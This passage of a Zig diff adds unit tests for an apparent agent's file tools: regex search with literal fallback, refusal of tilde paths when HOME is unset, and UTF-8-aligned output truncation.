+        try expectContains("say hello there", text, false);
+    }
+    {
+        const text = try runForTest(ctx, "search_files", "{\"pattern\":\"world$\"}");
+        defer allocator.free(text);
+        try expectContains("sample.txt:1: hello world", text, true);
+        try expectContains("sample.txt:4: helloworld", text, true);
+        try expectContains("world cup", text, false);
+    }
+    // \b enforces real word boundaries instead of matching literal 'b'.
+    {
+        const text = try runForTest(ctx, "search_files", "{\"pattern\":\"\\\\bhello\\\\b\"}");
+        defer allocator.free(text);
+        try expectContains("sample.txt:1: hello world", text, true);
+        try expectContains("sample.txt:2: say hello there", text, true);
+        try expectContains("helloworld", text, false);
+    }
+    // \xHH and \uXXXX escapes match properly.
+    {
+        const text = try runForTest(ctx, "search_files", "{\"pattern\":\"\\\\x68\\\\u0065llo world\"}");
+        defer allocator.free(text);
+        try expectContains("sample.txt:1: hello world", text, true);
+    }
+    // Invalid/unsupported regex with no literal match includes a concise fallback note.
+    for ([_][2][]const u8{
+        .{ "{\"pattern\":\"(unclosed\"}", "InvalidPattern" },
+        .{ "{\"pattern\":\"foo)bar(\"}", "InvalidPattern" },
+        .{ "{\"pattern\":\"(a)\\\\1\"}", "UnsupportedConstruct" },
+        .{ "{\"pattern\":\"(?=hello)\"}", "UnsupportedConstruct" },
+    }) |c| {
+        const text = try runForTest(ctx, "search_files", c[0]);
+        defer allocator.free(text);
+        try expectStartsWith("no matches for ", text);
+        try expectContains("regex failed to compile", text, true);
+        try expectContains(c[1], text, true);
+        try expectContains("literal search", text, true);
+    }
+    // Invalid regex that DOES match literally still returns the literal hit.
+    {
+        const text = try runForTest(ctx, "search_files", "{\"pattern\":\"foo(bar\"}");
+        defer allocator.free(text);
+        try expectContains("sample.txt:5: literal foo(bar here", text, true);
+    }
+    // Valid regex with no matches stays concise (no regex-compile-failure note).
+    {
+        const text = try runForTest(ctx, "search_files", "{\"pattern\":\"^nomatch$\"}");
+        defer allocator.free(text);
+        try expectStartsWith("no matches for \"^nomatch$\" in .", text);
+        try expectContains("regex failed to compile", text, false);
+    }
+}
+
+test "M-09: changeRoot and loadUserImage refuse tilde paths when HOME is unset instead of resolving to root" {
+    const a = std.testing.allocator;
+    const io = std.testing.io;
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const root = try tmp.dir.realPathFileAlloc(io, ".", a);
+    defer a.free(root);
+
+    for ([_][]const u8{ "~", "~/tmp", "  ~/tmp  " }) |arg| {
+        const cd = try changeRoot(a, io, root, "", arg);
+        switch (cd) {
+            .refused => |msg| try std.testing.expectEqualStrings("HOME is not set", msg),
+            else => return error.TestExpectedRefusal,
+        }
+        const img = try loadUserImage(a, io, root, "", arg);
+        switch (img) {
+            .refused => |msg| try std.testing.expectEqualStrings("HOME is not set", msg),
+            else => return error.TestExpectedRefusal,
+        }
+    }
+}
+
+test "utf8Floor, search_files, and read_file keep UTF-8 truncation aligned to codepoint boundaries" {
+    // Unit checks on utf8Floor for 1-, 2-, 3-, and 4-byte codepoints.
+    try std.testing.expectEqual(@as(usize, 0), utf8Floor("あ", 0));
+    try std.testing.expectEqual(@as(usize, 0), utf8Floor("あ", 1));
+    try std.testing.expectEqual(@as(usize, 0), utf8Floor("あ", 2));
+    try std.testing.expectEqual(@as(usize, 3), utf8Floor("あ", 3));
+    try std.testing.expectEqual(@as(usize, 3), utf8Floor("ああ", 4));
+    try std.testing.expectEqual(@as(usize, 3), utf8Floor("ああ", 5));
+    try std.testing.expectEqual(@as(usize, 6), utf8Floor("ああ", 6));
+    try std.testing.expectEqual(@as(usize, 0), utf8Floor("\xe3\x81", 2));
+    try std.testing.expectEqual(@as(usize, 1), utf8Floor("a\xf0\x9f\x98", 4));
+    try std.testing.expectEqual(@as(usize, 5), utf8Floor("a\xf0\x9f\x98\x80", 5));
+
+    const a = std.testing.allocator;
+    const io = std.testing.io;
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+
+    // 1. search_files truncates lines at byte 200: 70x "あ" (210 bytes) splits char #67 if not floored.
+    var long_line = std.ArrayList(u8).empty;
+    defer long_line.deinit(a);
+    for (0..70) |_| try long_line.appendSlice(a, "あ");
+    try long_line.append(a, '\n');
+    try tmp.dir.writeFile(io, .{ .sub_path = "utf8_line.txt", .data = long_line.items });
+
+    // 2. read_file truncates at max_read_bytes (262144): 262144 % 3 == 1 splits mid-codepoint if not floored.
+    var big = try a.alloc(u8, max_read_bytes + 2);
+    defer a.free(big);
+    var pos: usize = 0;
+    while (pos + 3 <= big.len) : (pos += 3) @memcpy(big[pos..][0..3], "あ");
+    while (pos < big.len) : (pos += 1) big[pos] = 'x';
+    try tmp.dir.writeFile(io, .{ .sub_path = "utf8_big.txt", .data = big });
+
+    var root_buf: [std.fs.max_path_bytes]u8 = undefined;
+    const root_len = try tmp.dir.realPath(io, &root_buf);
+    root_buf[root_len] = 0;
+    const root_z: [:0]const u8 = root_buf[0..root_len :0];
+    const ctx: Context = .{ .allocator = a, .io = io, .root = root_z, .vision = false };
+
+    const s_out = try run(ctx, "search_files", "{\"pattern\":\"あ\"}");
+    defer s_out.deinit(a);
+    try std.testing.expect(std.unicode.utf8ValidateSlice(s_out.text));
+    try std.testing.expect(std.mem.indexOf(u8, s_out.text, "utf8_line.txt:1: ") != null);
+
+    const r_out = try run(ctx, "read_file", "{\"path\":\"utf8_big.txt\"}");
+    defer r_out.deinit(a);
+    try std.testing.expect(std.unicode.utf8ValidateSlice(r_out.text));
+    try std.testing.expect(std.mem.indexOf(u8, r_out.text, "[truncated: showing the first 262143 bytes of 262146]") != null);
 }
